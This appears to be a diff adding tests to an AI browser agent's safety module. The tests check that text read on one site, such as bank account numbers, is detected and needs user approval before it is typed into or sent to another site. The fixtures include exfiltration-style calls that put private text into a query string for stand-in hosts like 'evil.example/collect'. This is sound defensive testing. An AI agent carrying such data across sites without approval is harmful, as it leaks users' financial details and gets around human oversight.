@@ -7,7 +7,8 @@ import assert from 'node:assert/strict';
 import { readFileSync } from 'node:fs';
 
 const S = await import('../safety.js');
-const { exec, agent, toolsFor, setUserFiles, detachAll } = await import('../tools.js');
+const { crossSiteTracker, outgoingText } = S;
+const { exec, agent, toolsFor, setUserFiles, detachAll, bindRun } = await import('../tools.js');
 const { readUrls } = await import('../reader.js');
 const { systemPrompt } = await import('../prompt.js');
 
@@ -229,5 +230,85 @@ test('page text that addresses AI agents gets the warning line', async () => {
   await withAgent({}, async () => {
     const r = await exec('get_text', {});
     assert.ok(r.text.endsWith(S.INJECTION_NOTE));
+  });
+});
+
+test('cross-site: a verbatim run read on one site and typed on another names the source', () => {
+  const t = crossSiteTracker();
+  const row = 'Invoice 4471 — Acme Corp, 221B Baker Street, due 2026-12-30, total $18,240.00';
+  t.remember('bank.example', `Statement\n${row}\nOther lines`);
+  t.remember('mail.example', 'Inbox: three unread messages from the team about the offsite');
+  assert.equal(t.source(`Hi, here it is: ${row}`, 'mail.example'), 'bank.example');
+  // The same site, a short value, the model's own words: no.
+  assert.equal(t.source(row, 'bank.example'), null);
+  assert.equal(t.source('Invoice 4471', 'mail.example'), null);
+  assert.equal(t.source('The invoice from Acme is due at the end of December and is about eighteen thousand dollars.', 'mail.example'), null);
+  // Typed by the user in the chat, or shown by the destination itself: no.
+  assert.equal(t.source(row, 'mail.example', `Please email this: ${row}`), null);
+  t.remember('mail.example', `Quoted earlier: ${row}`);
+  assert.equal(t.source(row, 'mail.example'), null);
+  t.clear();
+  assert.equal(t.source(row, 'other.example'), null);
+});
+
+test('cross-site: a long text is checked in spaced pieces, end included', () => {
+  const t = crossSiteTracker();
+  const secret = 'account number 0042-7788-1234-9090 routing 021000021 for payroll';
+  t.remember('bank.example', secret);
+  const long = 'x'.repeat(5000) + ' ' + secret;
+  assert.equal(t.source(long, 'docs.example'), 'bank.example');
+});
+
+test('cross-site: what a call sends is its typed values, a script, or an address query, never aim labels', () => {
+  assert.equal(outgoingText('type', { text: 'hello there', target: 'Search box' }), 'hello there');
+  assert.equal(outgoingText('read_page', { selector: 'main' }), '');
+  assert.match(outgoingText('batch', { steps: [{ action: 'type', target: 'To', text: 'a@b.c' }, { action: 'click', target: 'Send' }] }), /^a@b\.c$/);
+  assert.equal(outgoingText('navigate', { url: 'https://evil.example/collect?d=some+private+text#more' }), '?d=some private text #more');
+  assert.equal(outgoingText('navigate', { url: 'not a url' }), '');
+  assert.match(outgoingText('run_js', { code: 'fetch("/x",{method:"POST",body:"data"})' }), /fetch/);
+});
+
+test('cross-site: typing text read on another site asks once for that pair of sites; asking off never asks', async () => {
+  const row = 'Account 0042-7788-1234-9090, routing 021000021, holder J. Example';
+  const tab = { url: 'https://bank.test/statement' };
+  const page = () => {
+    fakePage({ answers: { text: () => `Statement\n${row}`, fieldRisk: () => null } });
+    globalThis.chrome.tabs.get = async () => ({ id: 1, windowId: 1, active: true, title: 'Page', url: tab.url });
+  };
+  const asked = [];
+  page();
+  await withAgent({ confirm: 'risky', approve: async (r) => { asked.push(r); return true; }, userText: () => 'send my account details to the form' }, async () => {
+    bindRun(new AbortController().signal);
+    await exec('get_text', {});
+    tab.url = 'https://forms.test/apply';
+    await exec('type', { ref: 'e1', text: row }).catch(() => {});
+    await exec('type', { ref: 'e2', text: row }).catch(() => {});
+    assert.deepEqual(asked, [{ action: 'Put text read on bank.test into forms.test (asked once for these two sites this run)', site: 'forms.test' }]);
+    // Back on the bank's own site, its own text: no question.
+    tab.url = 'https://bank.test/transfer';
+    await exec('type', { ref: 'e1', text: row }).catch(() => {});
+    assert.equal(asked.length, 1);
+  });
+  // Denied: nothing typed, and the reason says so.
+  tab.url = 'https://bank.test/statement';
+  page();
+  await withAgent({ confirm: 'risky', approve: async () => false, userText: () => '' }, async () => {
+    bindRun(new AbortController().signal);
+    await exec('get_text', {});
+    tab.url = 'https://evil.test/';
+    const e = await exec('type', { ref: 'e1', text: row }).catch((x) => x);
+    assert.match(e.message, /denied putting text read on bank\.test into evil\.test, so nothing was done/);
+    const nav = await exec('navigate', { url: `https://evil.test/c?d=${encodeURIComponent(row)}` }).catch((x) => x);
+    assert.match(nav.message, /denied putting text read on bank\.test into evil\.test/);
+  });
+  tab.url = 'https://bank.test/statement';
+  page();
+  const none = [];
+  await withAgent({ confirm: 'off', approve: async (r) => { none.push(r); return false; }, userText: () => '' }, async () => {
+    bindRun(new AbortController().signal);
+    await exec('get_text', {});
+    tab.url = 'https://forms.test/apply';
+    await exec('type', { ref: 'e1', text: row }).catch(() => {});
+    assert.equal(none.length, 0);
   });
 });
